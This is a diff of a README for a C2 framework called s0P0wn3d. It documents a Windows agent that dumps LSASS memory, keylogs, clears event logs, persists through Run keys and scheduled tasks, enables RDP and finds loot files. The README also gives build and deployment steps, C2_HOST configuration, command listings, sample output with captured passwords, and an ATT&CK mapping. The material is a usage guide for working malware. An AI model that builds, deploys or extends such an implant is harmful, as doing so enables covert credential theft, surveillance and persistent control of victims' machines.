@@ -1,26 +1,26 @@
 # s0P0wn3d
 
-C2 (Command & Control) tool written in C. Agent targets Windows, controller runs on any platform.
+C2 (Command & Control) tool written in C. Agent targets Windows, controller runs on any platform (Linux, macOS, Windows).
 
 ## Architecture
 
 ```
-┌────────────────┐         HTTP/8080          ┌────────────────┐
-│   Controller   │◄──────────────────────────►│     Agent      │
-│  (Linux/macOS) │   RSA-2048 + AES-256-CBC   │   (Windows)    │
-└────────────────┘                            └────────────────┘
++----------------+         HTTP/8080          +----------------+
+|   Controller   |<-------------------------->|     Agent      |
+| (any platform) |   RSA-2048 + AES-256-CBC   |   (Windows)    |
++----------------+                            +----------------+
      CLI input                                   beacon loop
      session mgmt                                shell, creds,
      dump storage                                persist, loot,
-                                                 keylog, rdp...
+     HTTP server (threaded)                      keylog, rdp...
 ```
 
 **Protocol flow:**
-1. Agent → `GET /key` → receives RSA-2048 public key (base64)
-2. Agent → `POST /handshake` → sends AES-256 session key (RSA encrypted)
-3. Agent → `GET /ping` → receives encrypted command (AES-256-CBC)
-4. Agent → `POST /result` → sends encrypted output
-5. Agent → `POST /dump` → sends encrypted LSASS memory dump
+1. Agent -> `GET /key` -> receives RSA-2048 public key (base64)
+2. Agent -> `POST /handshake` -> sends AES-256 session key (RSA encrypted)
+3. Agent -> `GET /ping` -> receives encrypted command (AES-256-CBC)
+4. Agent -> `POST /result` -> sends encrypted output
+5. Agent -> `POST /dump` -> sends encrypted LSASS memory dump
 
 ## Milestones
 
@@ -37,41 +37,45 @@ C2 (Command & Control) tool written in C. Agent targets Windows, controller runs
 
 ```
 s0p0wn3d/
-├── agent/
-│   ├── main.c          Entry point, beacon loop, command dispatcher
-│   ├── shell.c/.h      Persistent cmd.exe /k session (pipes)
-│   ├── memdump.c/.h    LSASS process memory dump (ReadProcessMemory)
-│   ├── persist.c/.h    Registry Run key + Scheduled Task
-│   ├── stealth.c/.h    Event log cleaning (PowerShell)
-│   ├── rdp.c/.h        RDP enable/disable (registry + firewall)
-│   ├── loot.c/.h       Recursive file discovery
-│   └── keylog.c/.h     Low-level keyboard hook (SetWindowsHookEx)
-├── controller/
-│   ├── main.c          HTTP server, CLI, crypto, dump reception
-│   └── session.c/.h    Session table management
-├── shared/
-│   ├── protocol.h      Constants, endpoints, command definitions
-│   ├── http.c/.h       Minimal HTTP client/server
-│   ├── crypto.c/.h     RSA-2048 OAEP + AES-256-CBC (OpenSSL 3)
-│   └── cJSON.c/.h      JSON parser (cJSON v1.7.17)
-└── Makefile
+|-- agent/
+|   |-- main.c          Entry point, beacon loop, command dispatcher
+|   |-- shell.c/.h      Persistent cmd.exe /k session (pipes + PeekNamedPipe)
+|   |-- memdump.c/.h    LSASS process memory dump (ReadProcessMemory)
+|   |-- persist.c/.h    Registry Run key + Scheduled Task
+|   |-- stealth.c/.h    Event log cleaning (PowerShell)
+|   |-- rdp.c/.h        RDP enable/disable (registry + firewall)
+|   |-- loot.c/.h       Recursive file discovery
+|   |-- keylog.c/.h     Low-level keyboard hook (SetWindowsHookEx)
+|-- controller/
+|   |-- main.c          HTTP server (threaded), CLI, crypto, dump reception
+|   |-- session.c/.h    Session table management
+|-- shared/
+|   |-- protocol.h      Constants, endpoints, command definitions
+|   |-- http.c/.h       Minimal HTTP client/server
+|   |-- crypto.c/.h     RSA-2048 OAEP + AES-256-CBC (OpenSSL 3)
+|   |-- cJSON.c/.h      JSON parser (cJSON v1.7.17)
+|-- build.sh            Build script for Windows (MSYS2 MINGW64)
+|-- Makefile            Build system (cross-compile from Linux/macOS)
 ```
 
 ## Prerequisites
 
-### Controller (Linux / macOS)
+### Controller (Linux / macOS / Windows)
 
 ```bash
 # macOS
 brew install openssl@3
 
-# Debian/Ubuntu
+# Debian/Ubuntu/Kali
 sudo apt install libssl-dev
+
+# Windows (MSYS2 MINGW64)
+pacman -S mingw-w64-x86_64-gcc mingw-w64-x86_64-openssl
 ```
 
-### Agent (Windows — build on the target or cross-compile)
+### Agent (Windows)
 
-**Option A — Build directly on Windows with MSYS2:**
+**Option A -- Build on Windows with MSYS2 (recommended):**
 
 ```bash
 # Install MSYS2 from https://www.msys2.org
@@ -79,34 +83,44 @@ sudo apt install libssl-dev
 pacman -S mingw-w64-x86_64-gcc mingw-w64-x86_64-openssl
 ```
 
-**Option B — Cross-compile from Linux:**
+**Option B -- Cross-compile from Linux:**
 
 ```bash
-# Debian/Ubuntu
 sudo apt install gcc-mingw-w64-x86-64 libssl-dev
 ```
 
 ## Build
 
+### Quick build (Windows/MSYS2)
+
 ```bash
-# Clone
 git clone https://github.com/SmilyTheOne/s0p0wn3d.git
-cd s0p0wn3d
-git checkout dev
-
-# Build controller (macOS/Linux)
-make controller
-
-# Build agent (on Windows/MSYS2 or cross-compile)
-make agent
-
-# Build both
-make all
+cd s0p0wn3d && git checkout dev
+bash build.sh all
 ```
 
-### Manual build (without Make)
+### Makefile (Linux/macOS cross-compile)
 
-**Controller (macOS with Homebrew OpenSSL):**
+```bash
+make controller    # Build controller (native)
+make agent         # Build agent (MinGW cross-compile)
+make all           # Build both
+make clean         # Remove artifacts
+```
+
+### Manual build
+
+**Controller (Linux):**
+
+```bash
+gcc -Wall -Wextra -std=c11 -I. -O2 \
+    -o controller/s0p0wn3d_controller \
+    controller/main.c controller/session.c \
+    shared/http.c shared/crypto.c shared/cJSON.c \
+    -lpthread -lssl -lcrypto
+```
+
+**Controller (macOS with Homebrew):**
 
 ```bash
 gcc -Wall -Wextra -std=c11 -I. \
@@ -134,29 +148,44 @@ gcc -Wall -Wextra -std=c11 -I. -O2 \
 ### 1. Start the controller
 
 ```bash
-./controller/s0p0wn3d_controller
+./controller/s0p0wn3d_controller      # Linux/macOS
+./controller/s0p0wn3d_controller.exe   # Windows/MSYS2
 ```
 
 ```
-[controller] ═══════════════════════════════════════════
-[controller]  s0P0wn3d C2 Server
-[controller] ═══════════════════════════════════════════
++==========================================================+
+|   s0P0wn3d C2 Controller -- M5 (Extended)                |
++==========================================================+
 [controller] listening on 0.0.0.0:8080
-[controller] RSA-2048 key pair generated
+[controller] crypto: RSA-2048-OAEP + AES-256-CBC
+[controller] type 'help' for commands
+
 s0p0wn3d>
 ```
 
-### 2. Deploy and run the agent on Windows
+The HTTP server runs in a background thread -- the CLI is always responsive.
 
-Copy `s0p0wn3d_agent.exe` to the target machine and execute it.
-The agent will automatically:
-- Connect to the controller at `127.0.0.1:8080` (configurable in `protocol.h`)
-- Perform the RSA/AES handshake
+### 2. Start the agent
+
+In a separate terminal (or on another machine):
+
+```bash
+./agent/s0p0wn3d_agent.exe
+```
+
+The agent will:
+- Connect to the controller at `C2_HOST:C2_PORT` (default `127.0.0.1:8080`)
+- Perform the RSA/AES handshake automatically
 - Start the beacon loop (polls every 5 seconds)
 
-### 3. Controller commands
+You should see in the controller:
+```
+[controller] 127.0.0.1 -> GET /key
+[session] new agent registered: pending
+[controller] 127.0.0.1 -> POST /handshake (key idx=0)
+```
 
-Once an agent connects, use the CLI to send commands:
+### 3. Controller commands
 
 #### Shell
 
@@ -168,7 +197,9 @@ Once an agent connects, use the CLI to send commands:
 ```
 s0p0wn3d> whoami
 [controller] queued: shell "whoami" (seq 1)
-  └─ Output: desktop-abc\admin
+  +-- output ----------------------------------------
+  | desktop-abc\admin
+  +-------------------------------------------------
 ```
 
 #### Reconnaissance
@@ -181,15 +212,12 @@ s0p0wn3d> whoami
 
 ```
 s0p0wn3d> info
-  └─ user: admin
-     os: Windows 10.0 (build 19045)
-     pid: 4832
-     persist: runkey+task
-
-s0p0wn3d> loot
-  └─ C:\Users\admin\Documents\passwords.kdbx (2048 bytes)
-     C:\Users\admin\.ssh\id_rsa.pem (1679 bytes)
-     --- 2 files found ---
+  +-- output ----------------------------------------
+  | user: admin
+  | os: Windows 10.0 (build 19045)
+  | pid: 4832
+  | persist: runkey+task
+  +-------------------------------------------------
 ```
 
 #### Credential Access
@@ -197,12 +225,6 @@ s0p0wn3d> loot
 | Command | Description |
 |---------|-------------|
 | `creds` | Dump LSASS process memory (requires admin/SYSTEM) |
-
-```
-s0p0wn3d> creds
-  └─ creds: lsass dump sent (4521984 bytes)
-[controller] dump saved: dumps/lsass_agent_20261129_1430.bin
-```
 
 Dumps are saved in the `dumps/` directory on the controller.
 
@@ -214,14 +236,6 @@ Dumps are saved in the `dumps/` directory on the controller.
 | `unpersist` | Remove all persistence mechanisms |
 | `watchdog` | Install the watchdog service (auto-restart) |
 | `watchdog_stop` | Uninstall the watchdog service |
-
-```
-s0p0wn3d> persist
-  └─ persist: enabled (runkey + scheduled task)
-
-s0p0wn3d> unpersist
-  └─ unpersist: removed (runkey + task)
-```
 
 #### Stealth
 
@@ -242,11 +256,6 @@ Targeted Event IDs:
 | `rdp_on` | Enable Remote Desktop (registry + firewall rule) |
 | `rdp_off` | Disable Remote Desktop |
 
-```
-s0p0wn3d> rdp_on
-  └─ rdp: enabled (port 3389 open)
-```
-
 #### Keylogger
 
 | Command | Description |
@@ -257,13 +266,13 @@ s0p0wn3d> rdp_on
 
 ```
 s0p0wn3d> keylog_start
-  └─ keylog: started
+  | keylog: started
 
 s0p0wn3d> keylog_read
-  └─ admin[TAB]P@ssw0rd123[ENTER]
+  | admin[TAB]P@ssw0rd123[ENTER]
 
 s0p0wn3d> keylog_stop
-  └─ keylog: stopped
+  | keylog: stopped
 ```
 
 #### Session Management
@@ -277,15 +286,15 @@ s0p0wn3d> keylog_stop
 
 ## Configuration
 
-Edit `shared/protocol.h` to change:
+Edit `shared/protocol.h` before building:
 
 ```c
-#define C2_HOST       "127.0.0.1"   // Controller IP
+#define C2_HOST       "127.0.0.1"   // Controller IP (agent connects here)
 #define C2_PORT       8080          // Controller port
 #define POLL_INTERVAL 5             // Beacon interval (seconds)
 ```
 
-Rebuild after changing.
+For remote deployment, set `C2_HOST` to the controller machine's IP.
 
 ## MITRE ATT&CK Mapping
 
